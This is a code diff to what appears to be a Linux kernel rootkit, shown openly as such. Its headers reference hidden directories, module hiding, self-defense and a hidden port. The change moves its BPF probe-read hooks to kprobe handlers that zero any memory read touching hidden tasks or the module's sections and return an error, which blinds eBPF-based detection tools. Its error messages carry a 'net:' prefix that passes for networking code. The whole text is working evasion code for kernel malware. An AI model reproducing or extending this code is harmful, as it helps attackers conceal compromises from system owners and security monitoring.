@@ -5,6 +5,8 @@
 #include "../include/hiding_directory_def.h"
 #include "../include/hide_module.h"
 #include "../include/selfdefense.h"
+#include <linux/kprobes.h>
+#include <linux/percpu.h>
 
 #ifndef HIDDEN_PORT
 #define HIDDEN_PORT     443
@@ -1351,83 +1353,108 @@ static notrace asmlinkage long hook_bpf_ia32(const struct pt_regs *regs)
                                 orig_bpf_ia32);
 }
 
-/* BPF probe-read helper redaction.  The iterator/ringbuf/perf hooks above
- * filter *events*; a tracing program can instead read kernel memory directly
- * through the probe-read helpers and exfiltrate it via a map.  Redact reads
- * that touch our module sections or a hidden task_struct.  This covers the
- * helper path only: direct BTF pointer loads (bpf_get_current_task_btf() or
- * typed fentry arguments) do not call these helpers and are intentionally
- * out of scope here. */
-typedef u64 (*nch_bpf_probe_read_fn)(void *dst, u32 size,
-                                     const void *unsafe_ptr);
-
-static notrace u64 nch_bpf_probe_read_common(void *dst, u32 size,
-                                             const void *unsafe_ptr,
-                                             nch_bpf_probe_read_fn orig)
+/* BPF probe-read helper redaction.
+ *
+ * bpf_probe_read_kernel/_str/compat live in kernel/trace/bpf_trace.c.
+ * kernel/trace is built without ftrace instrumentation (its Makefile strips
+ * CC_FLAGS_FTRACE), so fh_install_hook() fails with -EINVAL for these
+ * symbols (measured on 5.4/5.10/5.15/6.8).  Use a kprobe pre_handler
+ * instead: inspect (dst, size, unsafe_ptr), zero dst and skip the original
+ * with -EFAULT when the source overlaps a hidden task or module section.
+ * The pre_handler runs with interrupts disabled and must not sleep;
+ * sd_hidden_range() is lock-free for exactly this context.
+ *
+ * Direct BTF pointer loads do not call these helpers and remain out of
+ * scope (see research/surface_map.json bpf.probe_read_helpers). */
+#if defined(CONFIG_KPROBES)
+static notrace noinline unsigned long nch_bpf_probe_kp_ret_efault(void)
 {
-    if (!orig)
-        return (u64)-ENOSYS;
-    if (size && unsafe_ptr && sd_hidden_range(unsafe_ptr, size)) {
-        if (dst)
-            memset(dst, 0, size);
-        return (u64)-EFAULT;
+    return (unsigned long)-EFAULT;
+}
+
+DEFINE_PER_CPU(int, nch_bpf_probe_kp_active);
+
+static notrace int nch_bpf_probe_kp_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    void *dst = (void *)regs->di;
+    u32 size = (u32)regs->si;
+    const void *unsafe_ptr = (const void *)regs->dx;
+
+    (void)p;
+    if (!size || !unsafe_ptr || !sd_hidden_range(unsafe_ptr, size))
+        return 0;
+
+    if (this_cpu_inc_return(nch_bpf_probe_kp_active) != 1) {
+        this_cpu_dec(nch_bpf_probe_kp_active);
+        return 0;
     }
-    return orig(dst, size, unsafe_ptr);
+
+    if (dst)
+        memset(dst, 0, size);
+    regs->ip = (unsigned long)nch_bpf_probe_kp_ret_efault;
+    this_cpu_dec(nch_bpf_probe_kp_active);
+    return 1;
 }
 
+static notrace void nch_bpf_probe_kp_dummy_post(struct kprobe *p,
+                                                 struct pt_regs *regs,
+                                                 unsigned long flags) { }
+
+static const char * const nch_bpf_probe_kp_names[] = {
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,5,0)
-static nch_bpf_probe_read_fn orig_bpf_probe_read_kernel;
-static nch_bpf_probe_read_fn orig_bpf_probe_read_kernel_str;
-
-static notrace u64 hook_bpf_probe_read_kernel(void *dst, u32 size,
-                                              const void *unsafe_ptr)
-{
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read_kernel);
-}
-
-static notrace u64 hook_bpf_probe_read_kernel_str(void *dst, u32 size,
-                                                  const void *unsafe_ptr)
-{
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read_kernel_str);
-}
-
+    "bpf_probe_read_kernel",
+    "bpf_probe_read_kernel_str",
 #ifdef CONFIG_ARCH_HAS_NON_OVERLAPPING_ADDRESS_SPACE
-static nch_bpf_probe_read_fn orig_bpf_probe_read_compat;
-static nch_bpf_probe_read_fn orig_bpf_probe_read_compat_str;
+    "bpf_probe_read_compat",
+    "bpf_probe_read_compat_str",
+#endif
+#else
+    "bpf_probe_read",
+    "bpf_probe_read_str",
+#endif
+};
+static struct kprobe nch_bpf_probe_kps[ARRAY_SIZE(nch_bpf_probe_kp_names)];
+static int nch_bpf_probe_kp_count;
 
-static notrace u64 hook_bpf_probe_read_compat(void *dst, u32 size,
-                                              const void *unsafe_ptr)
+static notrace void nch_bpf_probe_kp_init(void)
 {
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read_compat);
+    size_t i;
+
+    for (i = 0; i < ARRAY_SIZE(nch_bpf_probe_kp_names); i++) {
+        unsigned long addr = (unsigned long)resolve_sym(nch_bpf_probe_kp_names[i]);
+        struct kprobe *kp;
+        int ret;
+
+        if (!addr)
+            continue;
+        kp = &nch_bpf_probe_kps[nch_bpf_probe_kp_count];
+        memset(kp, 0, sizeof(*kp));
+        kp->addr = (kprobe_opcode_t *)addr;
+        kp->pre_handler = nch_bpf_probe_kp_pre;
+        kp->post_handler = nch_bpf_probe_kp_dummy_post;
+        sd_protect_addr_named(addr, nch_bpf_probe_kp_names[i]);
+        ret = register_kprobe(kp);
+        if (ret == 0) {
+            nch_bpf_probe_kp_count++;
+        } else {
+            pr_err("net: bpf probe hook %s skipped (err %d)\n",
+                   nch_bpf_probe_kp_names[i], ret);
+            memset(kp, 0, sizeof(*kp));
+        }
+    }
 }
 
-static notrace u64 hook_bpf_probe_read_compat_str(void *dst, u32 size,
-                                                  const void *unsafe_ptr)
+static notrace void nch_bpf_probe_kp_exit(void)
 {
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read_compat_str);
-}
-#endif /* CONFIG_ARCH_HAS_NON_OVERLAPPING_ADDRESS_SPACE */
-#else /* < 5.5: bpf_probe_read/_str are the kernel-read helpers */
-static nch_bpf_probe_read_fn orig_bpf_probe_read;
-static nch_bpf_probe_read_fn orig_bpf_probe_read_str;
+    int i;
 
-static notrace u64 hook_bpf_probe_read(void *dst, u32 size,
-                                       const void *unsafe_ptr)
-{
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read);
+    for (i = 0; i < nch_bpf_probe_kp_count; i++)
+        unregister_kprobe(&nch_bpf_probe_kps[i]);
+    nch_bpf_probe_kp_count = 0;
 }
-
-static notrace u64 hook_bpf_probe_read_str(void *dst, u32 size,
-                                           const void *unsafe_ptr)
-{
-    return nch_bpf_probe_read_common(dst, size, unsafe_ptr,
-                                     orig_bpf_probe_read_str);
-}
+#else
+static notrace void nch_bpf_probe_kp_init(void) { }
+static notrace void nch_bpf_probe_kp_exit(void) { }
 #endif
 
 
@@ -1469,17 +1496,6 @@ static struct ftrace_hook hooks[] = {
     HOOK("bpf_trace_run11",           hook_bpf_trace_run11,           &orig_bpf_trace_run11),
     HOOK("bpf_trace_run12",           hook_bpf_trace_run12,           &orig_bpf_trace_run12),
     HOOK("___bpf_prog_run",           hook_bpf_prog_run_fn,           &orig_bpf_prog_run_fn),
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,5,0)
-    HOOK("bpf_probe_read_kernel",     hook_bpf_probe_read_kernel,     &orig_bpf_probe_read_kernel),
-    HOOK("bpf_probe_read_kernel_str", hook_bpf_probe_read_kernel_str, &orig_bpf_probe_read_kernel_str),
-#ifdef CONFIG_ARCH_HAS_NON_OVERLAPPING_ADDRESS_SPACE
-    HOOK("bpf_probe_read_compat",     hook_bpf_probe_read_compat,     &orig_bpf_probe_read_compat),
-    HOOK("bpf_probe_read_compat_str", hook_bpf_probe_read_compat_str, &orig_bpf_probe_read_compat_str),
-#endif
-#else
-    HOOK("bpf_probe_read",            hook_bpf_probe_read,            &orig_bpf_probe_read),
-    HOOK("bpf_probe_read_str",        hook_bpf_probe_read_str,        &orig_bpf_probe_read_str),
-#endif
 };
 #else
 /* <4.17: bodies are ftrace-style — registered but inert would crash
@@ -1513,6 +1529,8 @@ notrace int bpf_hook_init(void)
     find_config_map_va();
 #endif
 
+    nch_bpf_probe_kp_init();
+
     for (i = 0; i < ARRAY_SIZE(hooks); i++) {
         ret = fh_install_hook(&hooks[i]);
         if (ret == 0) {
@@ -1535,5 +1553,6 @@ notrace int bpf_hook_init(void)
 
 notrace void bpf_hook_exit(void)
 {
+    nch_bpf_probe_kp_exit();
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
